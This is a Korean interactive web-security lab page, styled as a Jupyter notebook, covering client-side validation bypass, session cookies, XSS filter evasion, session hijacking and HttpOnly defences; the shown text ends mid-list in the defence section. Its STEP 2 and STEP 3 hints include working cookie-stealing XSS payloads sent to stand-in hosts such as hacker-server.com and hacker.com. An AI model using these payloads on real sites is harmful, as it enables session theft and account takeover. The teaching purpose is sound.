@@ -1,0 +1,686 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Validation & Session 실습 랩 — Input/XSS/Cookie</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600&family=Noto+Sans+KR:wght@300;400;500;700&display=swap');
+:root {
+  --bg:#0d1117; --nb:#161b22; --cc:#0d1117; --br:#21262d;
+  --g:#3fb950; --r:#f85149; --y:#e3b341; --b:#58a6ff;
+  --p:#d2a8ff; --o:#ffa657; --c:#79c0ff;
+  --tx:#c9d1d9; --mu:#6e7681; --dm:#30363d;
+  --mono:'JetBrains Mono',monospace; --sans:'Noto Sans KR',sans-serif;
+}
+*{box-sizing:border-box;margin:0;padding:0;}
+body{background:var(--bg);color:var(--tx);font-family:var(--sans);min-height:100vh;}
+
+/* TOOLBAR */
+.tb{background:var(--nb);border-bottom:1px solid var(--br);padding:10px 28px;display:flex;align-items:center;gap:14px;position:sticky;top:0;z-index:100;}
+.tb-logo{font-family:var(--mono);font-size:13px;color:var(--o);font-weight:600;display:flex;align-items:center;gap:8px;}
+.logo-ic{width:24px;height:24px;background:var(--o);border-radius:5px;display:flex;align-items:center;justify-content:center;font-size:12px;color:#000;font-weight:700;}
+.tb-fn{font-family:var(--mono);font-size:13px;color:var(--tx);border-bottom:1px solid var(--mu);padding-bottom:1px;}
+.tb-r{margin-left:auto;display:flex;align-items:center;gap:10px;}
+.k-st{display:flex;align-items:center;gap:6px;font-family:var(--mono);font-size:11px;color:var(--mu);}
+.k-dot{width:7px;height:7px;border-radius:50%;background:var(--g);animation:blink 2.4s ease-in-out infinite;}
+@keyframes blink{0%,100%{opacity:1}50%{opacity:.3}}
+.run-all{background:rgba(63,185,80,.1);border:1px solid rgba(63,185,80,.35);color:var(--g);font-family:var(--mono);font-size:11px;font-weight:600;padding:5px 14px;border-radius:5px;cursor:pointer;transition:all .2s;letter-spacing:.5px;}
+.run-all:hover{background:rgba(63,185,80,.2);}
+
+/* PROGRESS */
+.prog{max-width:900px;margin:0 auto;padding:14px 20px 0;}
+.steps{display:flex;align-items:center;background:var(--nb);border:1px solid var(--br);border-radius:10px;padding:10px 18px;flex-wrap:wrap;gap:6px;}
+.s-lbl{font-family:var(--mono);font-size:10px;color:var(--mu);margin-right:4px;}
+.s-pill{font-family:var(--mono);font-size:10px;padding:3px 10px;border-radius:20px;border:1px solid var(--dm);color:var(--mu);cursor:pointer;transition:all .2s;white-space:nowrap;}
+.s-pill:hover{border-color:var(--b);color:var(--b);}
+.s-pill.done{border-color:var(--g);color:var(--g);background:rgba(63,185,80,.07);}
+.s-pill.active{border-color:var(--y);color:var(--y);background:rgba(227,179,65,.08);}
+
+/* NOTEBOOK */
+.nb{max-width:900px;margin:0 auto;padding:20px 20px 100px;}
+
+/* MARKDOWN */
+.md{border-radius:8px;border:1px solid var(--br);background:var(--nb);padding:18px 22px;margin-bottom:8px;line-height:1.85;font-size:14px;}
+.md.bl{border-left:3px solid var(--b);}
+.md.yl{border-left:3px solid var(--y);}
+.md.rl{border-left:3px solid var(--r);}
+.md.gl{border-left:3px solid var(--g);}
+.md.pl{border-left:3px solid var(--p);}
+.md h1{font-size:22px;font-weight:700;color:var(--tx);margin-bottom:10px;}
+.md h2{font-size:17px;font-weight:700;color:var(--tx);margin-bottom:8px;}
+.md h3{font-size:14px;font-weight:700;color:var(--tx);margin-bottom:8px;}
+.md p{color:var(--mu);margin-bottom:8px;}
+.md p:last-child{margin-bottom:0;}
+.md strong{color:var(--tx);font-weight:600;}
+.md code{font-family:var(--mono);font-size:12px;color:var(--o);background:rgba(255,166,87,.1);border-radius:3px;padding:1px 6px;}
+.md ul,.md ol{padding-left:20px;}
+.md li{color:var(--mu);margin-bottom:5px;}
+.badge{display:inline-block;font-family:var(--mono);font-size:10px;font-weight:600;letter-spacing:.8px;padding:3px 10px;border-radius:4px;margin-bottom:10px;}
+.badge.warn{background:rgba(248,81,73,.12);color:var(--r);border:1px solid rgba(248,81,73,.3);}
+.badge.info{background:rgba(88,166,255,.1);color:var(--b);border:1px solid rgba(88,166,255,.25);}
+.badge.tip{background:rgba(63,185,80,.1);color:var(--g);border:1px solid rgba(63,185,80,.25);}
+
+/* CODE CELLS */
+.cw{display:flex;gap:0;margin-bottom:6px;}
+.cg{width:52px;flex-shrink:0;display:flex;flex-direction:column;align-items:center;padding-top:12px;gap:6px;}
+.cnt{font-family:var(--mono);font-size:10px;color:var(--dm);white-space:nowrap;}
+.rbtn{width:26px;height:26px;border-radius:50%;border:1px solid var(--dm);background:transparent;color:var(--mu);cursor:pointer;font-size:9px;display:flex;align-items:center;justify-content:center;transition:all .2s;flex-shrink:0;}
+.rbtn:hover{border-color:var(--b);color:var(--b);background:rgba(88,166,255,.08);}
+.rbtn.ran{border-color:var(--g);color:var(--g);}
+.rbtn.running{border-color:var(--y);color:var(--y);animation:spin 1s linear infinite;}
+@keyframes spin{to{transform:rotate(360deg)}}
+.cb{flex:1;min-width:0;}
+.cc{background:var(--cc);border:1px solid var(--br);border-radius:8px;overflow:hidden;}
+.cc:focus-within{border-color:rgba(88,166,255,.4);}
+.ch{background:var(--nb);border-bottom:1px solid var(--br);padding:6px 14px;display:flex;align-items:center;gap:8px;}
+.lt{font-family:var(--mono);font-size:10px;font-weight:600;padding:2px 8px;border-radius:4px;letter-spacing:.5px;}
+.lt.py{background:rgba(255,166,87,.12);color:var(--o);border:1px solid rgba(255,166,87,.25);}
+.lt.js{background:rgba(227,179,65,.12);color:var(--y);border:1px solid rgba(227,179,65,.25);}
+.cf{font-family:var(--mono);font-size:10px;color:var(--dm);margin-left:auto;}
+.cd{padding:14px 18px;font-family:var(--mono);font-size:13px;line-height:1.8;overflow-x:auto;white-space:pre;}
+
+/* Syntax */
+.kw{color:#ff7b72;} .fn{color:#d2a8ff;} .st{color:#a5d6ff;} .cm{color:#484f58;font-style:italic;} .nm{color:#79c0ff;} .va{color:#ffa657;}
+.sk{color:#ff7b72;font-weight:600;} .si{color:#f85149;font-weight:700;} .ss{color:#3fb950;font-weight:600;}
+
+/* OUTPUT */
+.ow{margin-top:6px;margin-bottom:8px;}
+.oc{border:1px solid var(--br);border-radius:8px;overflow:hidden;}
+.oh{background:var(--nb);border-bottom:1px solid var(--br);padding:5px 14px;font-family:var(--mono);font-size:10px;color:var(--mu);display:flex;align-items:center;gap:8px;}
+.ob{background:#080e17;padding:12px 18px;font-family:var(--mono);font-size:13px;line-height:1.75;white-space:pre-wrap;min-height:32px;color:var(--tx);}
+.ob.ph{color:var(--dm);font-style:italic;}
+.og{color:var(--g);} .or{color:var(--r);} .oy{color:var(--y);} .ob2{color:var(--b);} .om{color:var(--mu);}
+
+/* INTERACTIVE */
+.iz{background:var(--nb);border:1px solid var(--br);border-radius:8px;padding:16px 20px;margin-bottom:8px;}
+.ir{display:flex;gap:10px;flex-wrap:wrap;align-items:flex-end;}
+.ig{flex:1;min-width:150px;}
+.il{font-family:var(--mono);font-size:11px;color:var(--mu);display:block;margin-bottom:5px;}
+.ni{width:100%;background:var(--cc);border:1px solid var(--br);border-radius:6px;padding:8px 12px;color:var(--tx);font-family:var(--mono);font-size:13px;outline:none;transition:border-color .2s;}
+.ni:focus{border-color:rgba(88,166,255,.5);}
+.eb{padding:8px 18px;border-radius:6px;font-family:var(--mono);font-size:12px;font-weight:600;cursor:pointer;border:none;transition:all .2s;letter-spacing:.5px;white-space:nowrap;flex-shrink:0;}
+.eb.v{background:rgba(248,81,73,.12);color:var(--r);border:1px solid rgba(248,81,73,.35);}
+.eb.v:hover{background:rgba(248,81,73,.22);}
+.eb.s{background:rgba(63,185,80,.1);color:var(--g);border:1px solid rgba(63,185,80,.28);}
+.eb.s:hover{background:rgba(63,185,80,.2);}
+.pr{display:flex;flex-wrap:wrap;gap:6px;margin-top:12px;}
+.pc{font-family:var(--mono);font-size:11px;padding:4px 10px;border-radius:5px;cursor:pointer;transition:all .15s;border:1px solid rgba(248,81,73,.25);background:rgba(248,81,73,.06);color:var(--r);}
+.pc:hover{background:rgba(248,81,73,.16);}
+.pc.g{border-color:rgba(63,185,80,.25);background:rgba(63,185,80,.06);color:var(--g);}
+.pc.g:hover{background:rgba(63,185,80,.16);}
+
+/* SECTION BREAK */
+.sb{display:flex;align-items:center;gap:14px;margin:36px 0 18px;}
+.sb-num{font-family:var(--mono);font-size:10px;font-weight:600;background:var(--nb);border:1px solid var(--br);padding:3px 10px;border-radius:4px;color:var(--mu);white-space:nowrap;}
+.sb-ttl{font-size:18px;font-weight:700;color:var(--tx);}
+.sb-ln{flex:1;height:1px;background:var(--br);}
+
+/* QUIZ */
+.qz{background:var(--nb);border:1px solid rgba(210,168,255,.2);border-radius:8px;padding:18px 22px;margin:8px 0;}
+.qz-q{font-size:14px;font-weight:500;color:var(--tx);margin-bottom:14px;}
+.qz-opts{display:flex;flex-direction:column;gap:8px;}
+.qz-o{background:var(--cc);border:1px solid var(--br);border-radius:6px;padding:10px 14px;cursor:pointer;font-size:13px;color:var(--mu);transition:all .2s;}
+.qz-o:hover{border-color:var(--b);color:var(--tx);}
+.qz-o.correct{border-color:var(--g);color:var(--g);background:rgba(63,185,80,.08);}
+.qz-o.wrong{border-color:var(--r);color:var(--r);background:rgba(248,81,73,.08);}
+.qz-fb{margin-top:12px;font-size:13px;font-family:var(--mono);display:none;}
+.qz-fb.show{display:block;}
+
+/* FINAL */
+.fin{text-align:center;padding:40px 24px;background:var(--nb);border:1px solid var(--br);border-radius:10px;margin-top:16px;display:none;}
+.fin.show{display:block;}
+.fi{font-size:48px;margin-bottom:12px;}
+.ft{font-size:20px;font-weight:700;color:var(--g);margin-bottom:6px;}
+.fs{font-size:13px;color:var(--mu);font-family:var(--mono);}
+
+@keyframes fadeUp{from{opacity:0;transform:translateY(6px)}to{opacity:1;transform:translateY(0)}}
+.anim{animation:fadeUp .3s ease;}
+
+/* BULLETIN BOARD */
+.board{border:1px solid var(--br);border-radius:8px;overflow:hidden;margin-bottom:10px;}
+.board-header{display:grid;grid-template-columns:40px 1fr 80px 90px;background:var(--nb);border-bottom:1px solid var(--br);padding:8px 14px;font-family:var(--mono);font-size:11px;color:var(--mu);font-weight:600;}
+.board-row{display:grid;grid-template-columns:40px 1fr 80px 90px;padding:11px 14px;border-bottom:1px solid var(--br);font-size:13px;align-items:center;cursor:pointer;transition:background .2s;}
+.board-row:last-child{border-bottom:none;}
+.board-row:hover{background:rgba(88,166,255,.05);}
+.board-row.active{background:rgba(248,81,73,.05);border-left:3px solid var(--r);}
+.board-num{font-family:var(--mono);font-size:11px;color:var(--mu);}
+.board-title{color:var(--tx);font-weight:500;display:flex;align-items:center;gap:7px;}
+.board-title .new{font-size:9px;background:var(--r);color:#fff;padding:1px 5px;border-radius:3px;font-weight:700;}
+.board-author{font-family:var(--mono);font-size:11px;color:var(--mu);}
+.board-date{font-family:var(--mono);font-size:11px;color:var(--mu);text-align:right;}
+.board-content{display:none;background:#060c14;border-top:1px dashed var(--r);padding:16px 20px;font-family:var(--mono);font-size:12px;line-height:1.8;}
+.board-content.open{display:block;animation:fadeUp .25s ease;}
+.board-xss{color:var(--y);background:rgba(227,179,65,.08);border:1px solid rgba(227,179,65,.2);border-radius:4px;padding:8px 12px;margin:10px 0;word-break:break-all;}
+
+/* result box */
+.res-v{background:rgba(248,81,73,.08);border:1px solid rgba(248,81,73,.3);border-radius:7px;padding:12px 16px;font-family:var(--mono);font-size:12px;line-height:1.8;margin-top:12px;}
+.res-g{background:rgba(63,185,80,.07);border:1px solid rgba(63,185,80,.25);border-radius:7px;padding:12px 16px;font-family:var(--mono);font-size:12px;line-height:1.8;margin-top:12px;}
+.res-y{background:rgba(227,179,65,.07);border:1px solid rgba(227,179,65,.25);border-radius:7px;padding:12px 16px;font-family:var(--mono);font-size:12px;margin-top:12px;}
+</style>
+</head>
+<body>
+
+<!-- TOOLBAR -->
+<div class="tb">
+  <div class="tb-logo"><div class="logo-ic">Py</div>Jupyter Lab</div>
+  <div class="tb-fn">validation_session_lab.ipynb</div>
+  <div class="tb-r">
+    <div class="k-st"><div class="k-dot"></div>Python 3 (flask, requests, validation) · 실행 준비</div>
+    <button class="run-all" onclick="runAll()">▶▶ 전체 실행</button>
+  </div>
+</div>
+
+<!-- PROGRESS -->
+<div class="prog">
+  <div class="steps">
+    <span class="s-lbl">STEP</span>
+    <span class="s-pill active" id="sp1" onclick="goStep(1)">1 · 프론트엔드 검증 우회</span>
+    <span class="s-pill" id="sp2" onclick="goStep(2)">2 · 세션과 쿠키 (Cookie)</span>
+    <span class="s-pill" id="sp3" onclick="goStep(3)">3 · 백엔드 맹점 (블랙리스트)</span>
+    <span class="s-pill" id="sp4" onclick="goStep(4)">4 · 세션 하이재킹 (XSS)</span>
+    <span class="s-pill" id="sp5" onclick="goStep(5)">5 · HttpOnly 와 방어 전략</span>
+    <span class="s-pill" id="sp6" onclick="goStep(6)">6 · 퀴즈</span>
+  </div>
+</div>
+
+<div class="nb">
+
+<!-- INTRO -->
+<div class="md rl" style="margin-top:20px">
+  <div class="badge warn">⚠ 보안 심화 모의 해킹 가이드</div>
+  <h1>🚧 입력값 맹신과 세션 하이재킹 분석</h1>
+  <p>SQL Injection의 핵심은 "사용자의 입력값을 그대로 믿은 것"에 있었습니다. 이 랩에서는 일반적인 입력값 검증이 해커에게 얼마나 쉽게 무너지는지 알아봅니다.</p>
+  <p>더불어, 공격자가 허술한 입력을 악용해 <strong>"관리자의 로그인 세션(쿠키)"</strong>을 훔치는 세션 하이재킹 과정을 데모합니다.</p>
+</div>
+
+<!-- ====== STEP 1 ====== -->
+<div class="sb" id="step1">
+  <div class="sb-num">STEP 1</div>
+  <div class="sb-ttl">프론트엔드 검증의 거짓말 (Client Bypass)</div>
+  <div class="sb-ln"></div>
+</div>
+
+<div class="md yl">
+  <h3>🤦 백엔드 없이 HTML/JS만 믿으면 안 되는 이유</h3>
+  <p>정상적인 일반 사용자는 화면에 보이는 텍스트 박스, 드롭다운, 라디오 버튼이 요구하는 대로만 데이터를 입력합니다.</p>
+  <p>하지만 <strong>해커는 화면(브라우저 UI)을 거치지 않습니다.</strong> 프론트엔드의 <code>&lt;input maxlength="5"&gt;</code> 제약이나 Javascript 정규식 검사는 브라우저 개발자 도구(F12)를 열고 코드를 조작하거나 허구의 패킷을 쏴버리면 그만입니다.</p>
+</div>
+
+<div class="cw">
+  <div class="cg"><span class="cnt">In [1]</span><button class="rbtn ran">▶</button></div>
+  <div class="cb">
+    <div class="iz" style="border-top:2px solid var(--r)">
+      <div style="font-family:var(--mono);font-size:11px;font-weight:600;color:var(--r);letter-spacing:.5px;margin-bottom:14px">ATTACK CHALLENGE 1 — HTML 속성 조작하기</div>
+      <div style="font-size:14px;color:var(--tx);margin-bottom:12px">아래 입력창은 HTML 태그에 <code>maxlength="5"</code> 속성이 걸려 있어 5글자 이상 입력되지 않습니다. 서버(백엔드)는 이 검증을 믿고 코드가 작성되어 있습니다.<br>
+      <strong>목표: 길이 제한을 뚫고 10글자 이상을 입력해 '서버 전송' 버튼을 클릭하세요. (개발자 도구 F12 활용)</strong></div>
+      
+      <div class="ir">
+        <div class="ig"><span class="il">5글자 제한 입력창</span>
+          <input class="ni" id="c1_input" maxlength="5" placeholder="최대 5자 입력 가능">
+        </div>
+        <button class="eb v" onclick="tryC1()">서버로 강제 전송</button>
+      </div>
+      <div id="c1_res"></div>
+    </div>
+  </div>
+</div>
+
+<!-- ====== STEP 2 ====== -->
+<div class="sb" id="step2">
+  <div class="sb-num">STEP 2</div>
+  <div class="sb-ttl">세션과 쿠키 (타겟 설정 및 무기 제작)</div>
+  <div class="sb-ln"></div>
+</div>
+
+<div class="md pl">
+  <div class="badge info">공격의 타겟 설정</div>
+  <h3>🍪 나를 기억해 (HTTP Stateless와 쿠키)</h3>
+  <p>해킹을 시작하기 전, 우리가 훔쳐야 할 '보물'이 무엇인지 알아야 합니다. 바로 브라우저가 들고 있는 <strong>관리자의 출입증(Session ID)</strong>입니다.</p>
+  <p>웹 서버는 이 사람이 로그인한 사람인지 매번 까먹기 때문에(Stateless), 로그인 시 랜덤한 번호가 적힌 쿠키를 발급하여 브라우저 지갑에 넣어줍니다. 이후 브라우저는 요청할 때마다 이 번호를 서버에 보여주며 인증을 시도합니다.</p>
+</div>
+
+<div class="cw">
+  <div class="cg"><span class="cnt">In [2]</span><button class="rbtn" id="rb2" onclick="runCell(2)">▶</button></div>
+  <div class="cb">
+    <div class="cc">
+      <div class="ch"><span class="lt py">Python</span><span class="cf">Flask_login.py</span></div>
+      <div class="cd"><span class="cm"># [일반적인 백엔드 로그인 시 세션 생성 과정]</span>
+<span class="kw">from</span> flask <span class="kw">import</span> session
+
+<span class="kw">def</span> <span class="fn">login_process</span>(<span class="va">username</span>, <span class="va">password</span>):
+    <span class="kw">if</span> <span class="fn">db_check_password</span>(<span class="va">username</span>, <span class="va">password</span>):
+        <span class="cm"># 암호가 맞으면 무작위 난수 Session ID를 발급하여 쿠키에 구워준다 (Set-Cookie)</span>
+        <span class="va">session</span>[<span class="st">'user_id'</span>] = <span class="va">username</span> 
+        <span class="kw">return</span> <span class="st">"Set-Cookie: PHPSESSID=a1b2c3d4e5f6g7h8; Path=/"</span></div>
+    </div>
+    <div class="ow">
+      <div class="oc" id="out2" style="display:none">
+        <div class="oh"><span>Out [2]</span><span style="margin-left:auto;color:var(--g)">● 실행 완료</span></div>
+        <div class="ob"><span class="om">브라우저: </span>로그인 성공! 쿠키 "PHPSESSID=a1b2c3d4e5f6..." 을 보관했습니다. 이제 서버 요청마다 이걸 함께 전송합니다.</div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="md rl anim" style="margin-top:10px">
+  <div class="badge warn">공격 무기 제작</div>
+  <h3>⚔️ 지갑 털기: document.cookie의 비밀</h3>
+  <p>해킹을 위해 훔쳐야 할 타켓(쿠키)을 알았습니다. 그렇다면 자바스크립트로 어떻게 이 쿠키를 훔쳐갈까요? 브라우저의 <strong>`document.cookie`</strong> 명령어를 사용하면 현재 사이트에 저장된 모든 쿠키를 한 줄의 글자(String)로 읽어올 수 있습니다.</p>
+  <p>해커는 이 정보를 읽어내어 본인의 서버로 전송하는 <strong>'탈취 스크립트(Payload)'</strong>를 만듭니다.</p>
+</div>
+
+<div class="cw">
+  <div class="cg"><span class="cnt">In [3]</span><button class="rbtn" id="rb3" onclick="runCell(3)">▶</button></div>
+  <div class="cb">
+    <div class="cc">
+      <div class="ch"><span class="lt js">Javascript</span><span class="cf">stealer_payload.js</span></div>
+      <div class="cd"><span class="cm">// [해커가 제작한 일반적인 탈취 스크립트 형태]</span>
+<span class="cm">// 1. 쿠키 정보를 읽어온다</span>
+<span class="kw">const</span> <span class="va">myWallet</span> = <span class="va">document</span>.<span class="va">cookie</span>;
+
+<span class="cm">// 2. 본인의 서버(hacker.com)로 이 정보를 실어 보낸다</span>
+<span class="fn">fetch</span>(<span class="st">'http://hacker-server.com/steal?data='</span> + <span class="va">myWallet</span>);
+
+<span class="cm">// 3. 한 줄로 요약하면 다음과 같은 무기가 됩니다.</span>
+<span class="cm">// &lt;script&gt;fetch('http://hacker-server.com/steal?c=' + document.cookie)&lt;/script&gt;</span></div>
+    </div>
+    <div class="ow">
+      <div class="oc" id="out3" style="display:none">
+        <div class="oh"><span>Out [3]</span><span style="margin-left:auto;color:var(--g)">● 페이로드 설계 완료</span></div>
+        <div class="ob"><span class="oy">[공격 설계 가이드]: </span>자바스크립트 한 줄만으로 사용자의 소중한 출입증(Session ID)을 외부 서버로 빼돌릴 수 있습니다. 
+이제 이 '무기'를 서비스의 취약한 곳(게시판 댓글 등)에 심을 수 있는지 확인해봅시다.</div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ====== STEP 3 ====== -->
+<div class="sb" id="step3">
+  <div class="sb-num">STEP 3</div>
+  <div class="sb-ttl">서버 사이드 검증 ─ 블로킹 우회 (침투 경로 확보)</div>
+  <div class="sb-ln"></div>
+</div>
+
+<div class="md gl">
+  <h3>🗡️ 침투를 위한 스크립트 삽입 경로 찾기</h3>
+  <p>보물을 찾았으니, 이제 그 보물을 훔칠 '명령어(스크립트)'를 게시판에 심어야 합니다. 하지만 서버가 호락호락하지 않습니다.</p>
+  <ul>
+    <li style="margin-bottom:6px"><strong>🖤 블랙리스트 (Blacklist) 방식:</strong> "이것, 저것 금지!" (예: `&lt;script&gt;` 태그 입력 금지)<br>
+    ➔ 해커는 이 목록에 없는 <strong>새로운 편법(우회)</strong>을 찾아냅니다. (예: `&lt;sCrIpT&gt;` 또는 `&lt;img onerror="..."&gt;`)</li>
+    <li><strong>🤍 화이트리스트 (Whitelist) 방식:</strong> "오로지 허가된 것만!" (예: 이메일 정규식만 가능)<br>
+    ➔ 가장 강력한 방어입니다. 하지만 많은 사이트가 여전히 허술한 블랙리스트 방식을 사용하고 있습니다.</li>
+  </ul>
+</div>
+
+<div class="cw">
+  <div class="cg"><span class="cnt">In [4]</span><button class="rbtn ran">▶</button></div>
+  <div class="cb">
+    <div class="iz" style="border-top:2px solid var(--r)">
+      <div style="font-family:var(--mono);font-size:11px;font-weight:600;color:var(--r);letter-spacing:.5px;margin-bottom:14px">ATTACK CHALLENGE 2 — 블랙리스트 우회하기 (XSS 삽입)</div>
+      <div style="font-size:14px;color:var(--tx);margin-bottom:12px">서버는 <code>&lt;script&gt;</code> 단어를 통째로 삭제(필터링)하고 있습니다. <strong>STEP 2에서 확인한 '탈취 스크립트'가 서버 필터링을 피해 무사히 저장될 수 있도록 우회 기법을 사용해 보세요.</strong></div>
+      
+      <details style="background:#060c14;border:1px solid var(--br);border-radius:7px;margin-bottom:14px;overflow:hidden">
+        <summary style="padding:12px 16px;font-size:12px;font-weight:600;color:var(--e3b341);cursor:pointer;list-style:none;user-select:none;display:flex;align-items:center;gap:8px">
+          <span style="color:var(--y)">💡 정답 확인 (힌트 펼치기)</span>
+          <span style="margin-left:auto;font-size:10px;color:var(--mu)">클릭하여 상세 코드 보기</span>
+        </summary>
+        <div style="padding:0 16px 16px;font-family:var(--mono);font-size:12px;border-top:1px solid var(--br);padding-top:12px">
+          <div style="margin-bottom:10px">
+            <span style="color:#6e7681;display:block;margin-bottom:4px"># 방법 1: 중첩 태그 활용</span>
+            <code style="color:var(--tx);display:block;background:#0d1117;padding:8px;border-radius:4px">&lt;scr&lt;script&gt;ipt&gt;fetch('http://hacker.com?c=' + document.cookie)&lt;/script&gt;</code>
+          </div>
+          <div>
+            <span style="color:#6e7681;display:block;margin-bottom:4px"># 방법 2: 이미지 태그 속성 활용 (권장)</span>
+            <code style="color:var(--tx);display:block;background:#0d1117;padding:8px;border-radius:4px">&lt;img src=x onerror="fetch('http://hacker.com?c=' + document.cookie)"&gt;</code>
+          </div>
+          <div style="margin-top:12px;color:var(--mu);font-size:11px">
+            ※ 서버 수신 시 <code>&lt;script&gt;</code> 가 삭제된 후 남은 코드가 브라우저에서 실행되는 원리입니다.
+          </div>
+        </div>
+      </details>
+
+      <div class="ir">
+        <div class="ig"><span class="il">게시물 댓글 작성 (XSS 공격 코드 심기)</span>
+          <input class="ni" id="c2_input" placeholder="XSS 페이로드 입력 (예: <script> 안 됨)">
+        </div>
+        <button class="eb v" onclick="tryC2()">댓글 작성 (공격 시도)</button>
+      </div>
+      <div id="c2_res"></div>
+    </div>
+  </div>
+</div>
+
+<!-- ====== STEP 4 ====== -->
+<div class="sb" id="step4">
+  <div class="sb-num">STEP 4</div>
+  <div class="sb-ttl">세션 하이재킹 (타겟과 침투 경로의 결합)</div>
+  <div class="sb-ln"></div>
+</div>
+
+<div class="md yl">
+  <div class="badge warn">치명적 공격 구현</div>
+  <h3>🚨 지뢰를 밟은 관리자</h3>
+  <p>이제 STEP 2에서 만든 <strong>탈취 무기(Payload)</strong>가 STEP 3에서 게시판 DB에 심겨 있는 상황입니다. 아래는 관리자가 보는 <strong><em>실제 사내 게시판 화면</em></strong>입니다.</p>
+  <p>직접 관리자가 되어 게시글 제목을 클릭해 보세요. 글을 읽는 순간 무슨 일이 벌어지는지 확인하세요.</p>
+</div>
+
+<div class="cw">
+  <div class="cg"><span class="cnt">In [5]</span><button class="rbtn ran">▶</button></div>
+  <div class="cb">
+    <div class="iz" style="border-top:2px solid var(--r);padding-bottom:0">
+      <div style="font-family:var(--mono);font-size:11px;font-weight:600;color:var(--r);letter-spacing:.5px;margin-bottom:14px">ATTACK CHALLENGE 3 — 관리자 시점 게시판 (클릭하여 글 열기)</div>
+
+      <!-- 가상 게시판 -->
+      <div class="board">
+        <div class="board-header">
+          <span>번호</span><span>제목</span><span>작성자</span><span>날짜</span>
+        </div>
+        <!-- 일반 글 (미끼) -->
+        <div class="board-row" style="cursor:default;color:var(--mu)">
+          <span class="board-num">3</span>
+          <span class="board-title">2분기 서버 점검 일정 공유</span>
+          <span class="board-author">인프라팀</span>
+          <span class="board-date">2026-04-08</span>
+        </div>
+        <div class="board-row" style="cursor:default;color:var(--mu)">
+          <span class="board-num">2</span>
+          <span class="board-title">개인정보 처리방침 개정 안내</span>
+          <span class="board-author">준법팀</span>
+          <span class="board-date">2026-04-09</span>
+        </div>
+        <!-- 악성 글 (클릭 유도) -->
+        <div class="board-row" id="malicious-row" onclick="tryC3()">
+          <span class="board-num" style="color:var(--r)">1</span>
+          <span class="board-title">
+            <span class="new">NEW</span>
+            [긴급] 관리자 계정 보안 취약점 패치 필독 안내
+          </span>
+          <span class="board-author" style="color:var(--y)">보안팀</span>
+          <span class="board-date">2026-04-10</span>
+        </div>
+        <!-- 펼쳐지는 게시글 본문 -->
+        <div class="board-content" id="board-post">
+          <div style="color:var(--mu);margin-bottom:10px">작성자: <span style="color:var(--y)">보안팀 (security@company.internal)</span> &nbsp;|&nbsp; 조회수: <span id="view-count">1</span></div>
+          <div style="color:var(--tx);margin-bottom:12px;line-height:1.9">
+            안녕하세요, 보안팀입니다.<br>
+            금일 오전 당사 웹 서비스에서 긴급 보안 취약점이 발견되었습니다.<br>
+            아래 첨부된 보안 패치 스크립트를 확인하시고 관련 내용을 숙지해 주시기 바랍니다.
+          </div>
+          <div style="color:var(--mu);font-size:11px;margin-bottom:6px">📎 첨부된 보안 스크립트 (서버에 저장된 원본):</div>
+          <div class="board-xss" id="injected-script"><!-- 로딩 중... --></div>
+          <div style="color:var(--mu);font-size:11px;margin-top:10px">※ 문의사항은 내선 1234로 연락 바랍니다.</div>
+        </div>
+      </div>
+
+      <!-- 탈취 로그 결과 -->
+      <div id="c3_res" style="margin-top:14px;font-family:var(--mono);font-size:12px"></div>
+    </div>
+  </div>
+</div>
+
+<!-- ====== STEP 5 ====== -->
+<div class="sb" id="step5">
+  <div class="sb-num">STEP 5</div>
+  <div class="sb-ttl">방어 전략 (HttpOnly & 최신 보안 플래그)</div>
+  <div class="sb-ln"></div>
+</div>
+
+<div class="md gl">
+  <div class="badge tip">보안 필수 정책</div>
+  <h3>🔒 자바스크립트는 내 지갑에 손대지 마! (HttpOnly)</h3>
+  <p>세션 탈취 방어의 가장 기본 수단은 백엔드에서 쿠키를 세팅할 때 <strong>`HttpOnly` 플래그</strong>를 달아주는 것입니다. 이 옵션이 켜진 쿠키는 오직 브라우저 엔진이 HTTP 네트워크 통신(fetch, axios 등)을 백그라운드에서 수행할 때만 '자동으로' 헤더에 실어서 보냅니다. <strong>프론트엔드에 작성된 Javascript 코드(<code>document.cookie</code>)로는 쿠키 값을 절대 열람하거나 훔쳐볼 수 없도록 브라우저 단에서 원천 차단</strong>됩니다. 바로 이것이 프론트엔드 개발자가 fetch나 axios 옵션에서 일일이 쿠키를 적어 넣지 않고 브라우저에게 보안과 전송을 전적으로 일임하는 이유입니다.</p>
+  <ul>
+    <li><strong>Secure 플래그:</strong> 평문 HTTP가 아닌 암호화된 HTTPS 채널에서만 쿠키 전송을 허락합니다. 카페 와이파이에서 옆 사람이 공유기 패킷을 탈취(Sniffing)해도 내용이 보이지 않습니다.</li>
+    <li><strong>SameSite 플래그:</strong> 해커의 엉뚱한 사이트(A)에서 우리 서버(B)로 악의적인 요청을 보낼 때, 브라우저가 판단하여 쿠키를 딸려 보내지 않도록 차단하는 설정(CSRF 공격 방어)입니다.</li>
+  </ul>
+
+  <div style="margin-top:14px;padding:14px;background:rgba(88,166,255,.05);border-left:3px solid var(--b);border-radius:4px;">
+    <strong style="color:var(--tx)">💡 [실무 상식] 프론트엔드 개발자는 코드로 무얼 짜야 하나요?</strong><br>
+    <ul style="font-size:13px;color:var(--mu);margin-top:6px;padding-left:18px;">
+      <li style="margin-bottom:6px"><strong>1. 단일 도메인 환경 (Same-Origin):</strong> 프론트엔드 화면과 백엔드 API가 동일한 단일 서버나 도메인에서 돌고 있다면(예: 리액트 빌드물을 스프링에 통합 배포), 브라우저가 조건 없이 알아서 쿠키를 쏴줍니다. 프론트 개발자가 짤 코드는 '0' 줄입니다.</li>
+      <li style="margin-bottom:6px"><strong>2. CORS 분리 환경 & 세션 쿠키:</strong> 프론트와 API 서버를 완전히 다르게 띄운 상황에서는 보안상 브라우저가 타 서버로의 쿠키 발송을 차단합니다. 이때 프론트엔드가 <code>axios.defaults.withCredentials = true;</code> 라는 옵션 한 줄을 활성화해 주어야 비로소 브라우저가 봉인된 지갑을 열고 API 통신에 쿠키를 뿜어냅니다.</li>
